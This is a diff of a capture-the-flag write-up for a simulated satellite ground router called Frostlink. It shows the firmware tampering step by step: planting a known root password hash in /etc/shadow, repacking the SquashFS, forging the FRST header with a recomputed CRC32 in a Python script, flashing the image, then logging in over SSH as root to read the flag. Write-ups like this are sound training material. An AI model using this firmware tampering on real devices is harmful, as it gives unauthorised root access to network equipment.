@@ -21,7 +21,7 @@ The bench is a hardware mini-game — dump the flash chip to recover the image. 
 
 <img width="1154" height="861" alt="image" src="https://github.com/user-attachments/assets/51716d38-d850-4ff5-9038-4a28f7f9ea3e" />
 
-To gain command-line diagnostic access, follow these steps:
+To gain command-line diagnostic access, follow these steps (However, this is not necessary to solve the objective):
 - Connect the **USB-TTL adapter**
 - Connect jumper wires as follows:
   - GND to GND  (Voltage ground is always common)
@@ -152,7 +152,7 @@ Open `rootfs/opt/frostlink/frostlinkd` and find the `handle()` method and insert
 ```
 
 
-Next we need to plant a known root password.  By digging around the extracted filesystem a bit further we find that the firmware ships with [Dropbear SSH](https://matt.ucc.asn.au/dropbear/dropbear.html).  It's config file (in `/etc/config/dropbear` tells us that `option RootPasswordAuth 'on'`  which means that the router accepts password-based SSH logins for the `root` user.  The password for the `root` user (or rather - its hash) is stored in `/etc/shadow` and dropbear compares the user input to the password stored in this file.  Therefore we can simply change the password hash in `/etc/shadow` to the hash of a password we know
+Next we need to plant a known root password.  By digging around the extracted filesystem a bit further we find that the firmware ships with [Dropbear SSH](https://matt.ucc.asn.au/dropbear/dropbear.html).  It's config file (in `/etc/config/dropbear` tells us that `option RootPasswordAuth 'on'`  which means that the router accepts password-based SSH logins for the `root` user.  The password for the `root` user (or rather - its hash) is stored in `/etc/shadow` and dropbear compares the user input to the password stored in this file.  Therefore we can simply change the password hash in `/etc/shadow` to the hash of a password we know such as **frostlink**.
 
 ```bash
 └─$ cat ~/rootfs/etc/config/dropbear 
@@ -199,22 +199,63 @@ logd:x:0:0:99999:7:::
 ubus:x:0:0:99999:7:::
 ```
 
-
+Now we can re-compress the SquashFS with the same parameters that the original used:
 
 ```bash
-mksquashfs build_rootfs new.squashfs -comp xz -b 262144 -noappend -all-root
-python3 -c 'import struct,zlib; sq=open("new.squashfs","rb").read(); \
-open("tamper.bin","wb").write(struct.pack("<4sIII",b"FRST",len(sq),zlib.crc32(sq)&0xffffffff,1)+sq)'
+sudo mksquashfs rootfs new.squashfs -comp xz -b 262144 -noappend -all-root
 ```
 
-The recomputed CRC32 makes the portal accept it.
+Next we need to add the `FRST` header back with a valid CRC32 checksum, file size and version:
 
-Flash, boot, and read the feed:
-- Portal → **Flash Firmware** → upload `tamper.bin` → **Flash**. Status flips to **CUSTOM / SAT LINK UP / SSH UP**.
+```python
+# build_fw.py
+import struct, zlib
+sq  = open("new.squashfs", "rb").read()
+crc = zlib.crc32(sq) & 0xffffffff
+hdr = struct.pack("<4sIII", b"FRST", len(sq), crc, 1)   # magic, size, CRC32, version
+open("frostlink-fw-tamper.bin", "wb").write(hdr + sq)
+print(f"built frostlink-fw-tamper.bin  size={len(sq)}  crc={crc:#010x}")
+```
 
-<img width="893" height="771" alt="image" src="https://github.com/user-attachments/assets/55d1f313-ec13-4623-a6e5-3a7d6ced6929" />
+```bash
+└─$ sudo chmod +X build_fw.py
+└─$ python build_fw.py  
+built frostlink-fw-tamper.bin  size=12382208  crc=0xd639aa2d
+```
 
-- `ssh root@34.61.1.16` (management address) with the planted password.
+This generated the new firmware, with our planted root password, dump block and valid CRC32: [frostlink-fw-tamper.bin](Assets/frostlink-fw-tamper.bin).
+
+Back in the Frostlink Router Portal, we can now upload our tampered firmware file using the **Flash Firmware** button.  After a few seconds the status flips to **CUSTOM / SAT LINK UP / SSH UP**.
+
+<img width="760" height="837" alt="image" src="https://github.com/user-attachments/assets/71056ab7-7805-42c1-85d2-2a55229f9732" />
+
+We can now simply ssh into the router at the management IP address as `root` with the password we planted earlier:
+
+```bash
+└─$ ssh root@136.80.97.38
+The authenticity of host '136.80.97.38 (136.80.97.38)' can't be established.
+ED25519 key fingerprint is: SHA256:tMkuQFHIBvJ1ANNRMDYrRh/B2rNDog9HfXwPLjmhmVE
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '136.80.97.38' (ED25519) to the list of known hosts.
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+root@136.80.97.38's password: 
+
+
+BusyBox v1.36.1 (2026-10-22 21:58:03 UTC) built-in shell (ash)
+
+  ___             _   _    _      _
+ | __| _ ___ __ _| |_| |  (_)_ _ | |__
+ | _| '_/ _ (_-<|  _| |__| | ' \| / /
+ |_||_| \___/__/ \__|____|_|_||_|_\_\
+ FrostLink Ground Router  fw v2.2.3
+ ------------------------------------
+root@frostlink-gw-0147:~# 
+```
+
+The decrypted feed is now waiting for us at `/tmp/frostlink_broadcast.json`
 
 ```bash
 root@frostlink-gw-0147:~# ls /tmp/
@@ -238,17 +279,13 @@ root@frostlink-gw-0147:~# cat /tmp/frostlink_broadcast.json
 {"sat_id": "FL-00147", "recipient": "jfrost-tablet", "lat": 89.14527, "lon": -14.96348, "rssi": -55, "targets": 1084}
 {"sat_id": "FL-00147", "recipient": "jfrost-tablet", "lat": 89.11416, "lon": -106.33648, "rssi": -50, "targets": 752}
 {"sat_id": "FL-00147", "recipient": "thermostat-b2", "lat": 89.50582, "lon": 6.27615, "rssi": -42, "targets": 800}
-root@frostlink-gw-0147:~# logread | grep FROSTLINK-BROADCAST
-root@frostlink-gw-0147:~#
 ```
 
-- `cat /tmp/frostlink_broadcast.json` — the decrypted beacons stream in. The `recipient: "ALL"` beacon holds the standing directive = **the flag**:
+One of the messages stands out as our flag:
 
 ```json
 {"sat_id":"FL-00147","recipient":"ALL","status":"NOMINAL","directive":"frostlink{c0ld_w4r_in_the_c10uds}"}
 ```
-
-The rest of the feed is targeting telemetry: `FL-00147` streaming coordinates at **lat ≈ 89.x° N** (over the North Pole) with `targets` counts in the hundreds/thousands per ping.
 
 
 
